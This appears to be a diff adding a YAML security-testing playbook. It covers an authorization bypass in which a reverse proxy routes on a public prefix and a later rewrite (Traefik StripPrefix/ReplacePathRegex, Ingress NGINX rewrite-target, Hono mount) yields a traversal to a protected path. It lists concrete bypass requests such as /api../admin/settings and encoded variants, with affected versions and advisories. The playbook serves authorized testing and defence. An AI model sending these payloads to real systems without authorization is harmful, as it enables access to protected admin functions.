@@ -1,0 +1,160 @@
+schema_version: "1.1.0"
+id: rewrite-prefix-traversal
+title: "Rewrite and strip-prefix traversal: /api../admin picks the public route, the rewrite turns it into /admin"
+summary: >
+  A proxy picks the route (and its auth middleware) on the incoming path, then a rewrite
+  middleware changes the path: StripPrefix, StripPrefixRegex, ReplacePathRegex, an Ingress
+  NGINX rewrite-target, a framework's mount(). When the prefix match does not require a
+  separator, "/api../admin" matches the public /api route as one ordinary segment, the
+  rewrite leaves "../admin", and the proxy or the backend resolves that to /admin, which has
+  its own protected route. The auth check ran for the wrong route. 2026 advisories hit
+  Traefik four times and Hono once. Distinct from middleware-path-encoding-bypass (one app's
+  middleware matches a different spelling of the path than its router) and from
+  traefik-sanitizepath-dot-segment-param-bypass (dot segments the sanitizer misses before
+  routing): here the traversal is created by the rewrite, after routing.
+category: web-appsec
+tags: [reverse-proxy, path-rewrite, strip-prefix, path-traversal, authz-bypass, traefik, ingress-nginx, hono]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when a proxy refuses some paths with an auth middleware (a 401 with a Basic or
+    Digest challenge, a forward-auth redirect, an IP allowlist 403) while a public prefix
+    reaches what looks like the same backend with the prefix removed or rewritten (an /api
+    route whose backend errors or links show paths without /api).
+  required_signals:
+    - web.proxy.present
+    - web.response.fingerprint.traefik
+    - access_control.function_level.enforced_at_edge
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: public_prefix
+    type: string
+    description: A public route prefix that the proxy rewrites before the backend sees it, e.g. /api.
+  - name: protected_path
+    type: string
+    description: A path the proxy protects with its own route and auth middleware, e.g. /admin/settings.
+  - name: bypass_request
+    type: string
+    description: The traversal form that reached the protected path.
+
+workflow_start: find-rewritten-prefix
+steps:
+  - id: find-rewritten-prefix
+    intent: >
+      Find a public prefix the proxy rewrites. Signs: the backend's 404 or error pages, echoed
+      paths, redirects or links show the path without the prefix (/api/status served as
+      /status); Ingress manifests or docs with rewrite-target; a Traefik fingerprint (the
+      realm="traefik" challenge, its 404 text "404 page not found"). Note whether the prefix
+      is matched without a trailing separator.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/api/no-such-page-7c1   (does the error mention /no-such-page-7c1 without /api?)"
+    captures:
+      - name: public_prefix
+        from: derived
+    pivots:
+      on_completion: [baseline-control]
+
+  - id: baseline-control
+    intent: >
+      Find a protected path on the same host and record that it is refused, both directly and
+      through a plain dot-segment from the public prefix (most entry points resolve /api/../x
+      before routing, so that should be refused too). If the protected path is refused only by
+      the backend itself (no edge challenge), this playbook does not apply.
+    impact: read_only
+    consumes: [public_prefix]
+    payloads:
+      - "GET {{TARGET_URL}}/admin/settings   expect: 401/403 from the proxy"
+      - "GET {{TARGET_URL}}{{public_prefix}}/../admin/settings   expect: refused the same way"
+    success_indicators:
+      - kind: http
+        status: 401
+        match: "the protected path is refused by the proxy, directly and via a plain dot-segment"
+        confidence: high
+    captures:
+      - name: protected_path
+        from: derived
+    pivots:
+      on_success: [traversal-variants]
+      on_failure: [done-negative]
+
+  - id: traversal-variants
+    intent: >
+      Glue the dot-segment to the public prefix, so the router still sees the public prefix and
+      one ordinary segment, then let the rewrite leave the traversal behind. One form at a time;
+      do not follow redirects.
+    impact: noisy
+    consumes: [public_prefix, protected_path]
+    payloads:
+      - "StripPrefix: GET {{TARGET_URL}}{{public_prefix}}../admin/settings, and {{public_prefix}}%2e%2e/admin/settings   (Traefik v2 < 2.11.48, v3 < 3.6.19, 3.7.0 to < 3.7.3, CVE-2026-48020; the vulnerable Traefik resolves the leftover ../ itself and forwards /admin/settings)"
+      - "ReplacePathRegex with a capture that needs no separator (e.g. regex ^/api(.*), replacement /$1): the same /api../admin/settings and /api%2e%2e/ forms; Traefik forwards /../admin/settings and the backend must resolve it   (Traefik v2 <= 2.11.51, v3 <= 3.6.22, 3.7.0 to 3.7.6, CVE-2026-65600)"
+      - "Ingress NGINX provider with rewrite-target and a path like /api(.*) and target /$1: GET /api../admin   (Traefik v3.7.0 to 3.7.7, CVE-2026-67309)"
+      - "StripPrefixRegex in front of ForwardAuth, BasicAuth or DigestAuth: put a dot or a percent-encoded character inside the stripped prefix so the raw path is sliced at the wrong offset and becomes /./admin/secret; ForwardAuth sees that in X-Forwarded-Uri and the backend resolves it   (Traefik v2 < 2.11.43, v3 < 3.6.14, 3.7.0-ea.1 to < 3.7.0-rc.2, CVE-2026-40912; the exact prefix depends on the regex)"
+      - "Hono app.mount(): requests whose path or mount prefix contains percent-encoded non-ASCII characters are stripped at the wrong offset, so the sub-app routes a different path than intended   (hono < 4.12.21, CVE-2026-47676; the advisory gives no traversal recipe, so treat it as something to try against mounted sub-apps)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the protected path's content, served without the proxy's auth challenge"
+        confidence: high
+        note: >
+          A 400 is the fixed Traefik rejecting a rewritten path that is not in normal form
+          (since 3.6.19 for StripPrefix and 3.6.23 for ReplacePathRegex). On 3.6.23 a
+          ReplacePathRegex config like ^/api(.*) -> /$1 also answers 400 for ordinary
+          /api/status, because the result //status is not in normal form either. Confirmed in
+          labs/reference: on Traefik 3.6.17 /api../admin/settings returns the admin page, and
+          3.6.19 answers 400.
+    captures:
+      - name: bypass_request
+        from: derived
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Confirm the bypass: the traversal form returns the protected content, the direct and
+      plain dot-segment requests are still refused, and the public prefix still works. Repeat
+      once.
+    impact: read_only
+    consumes: [bypass_request]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "protected content only through the rewrite traversal"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a path rewrite after routing turned a public-route request into a protected path without the protected route's auth.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - no rewritten public prefix, the protected path is checked by the backend
+      itself, the prefix match requires a separator, or the proxy rejects non-normal rewritten
+      paths.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/rewrite-prefix-traversal.lab.mjs
+  date: "2026-12-09"
+  source: "https://github.com/advisories/GHSA-xf64-8mw2-4gr2"
+
+references:
+  - "https://github.com/advisories/GHSA-xf64-8mw2-4gr2 (Traefik StripPrefix route-level auth bypass, CVE-2026-48020, 2026-06-11)"
+  - "https://github.com/advisories/GHSA-cxjq-mrr5-89rv (Traefik ReplacePathRegex path traversal, CVE-2026-65600, 2026-08-06)"
+  - "https://github.com/advisories/GHSA-8rxv-jg7p-wvg3 (Traefik Ingress NGINX rewrite-target traversal, CVE-2026-67309, 2026-08-06)"
+  - "https://github.com/advisories/GHSA-6jwx-7vp4-9847 (Traefik StripPrefixRegex Path/RawPath desync, CVE-2026-40912, 2026-04-24)"
+  - "https://github.com/advisories/GHSA-2gcr-mfcq-wcc3 (hono app.mount() strips the prefix from the undecoded path, CVE-2026-47676, 2026-06-04)"
+  - "CWE-22 (Path Traversal), CWE-288, CWE-863"
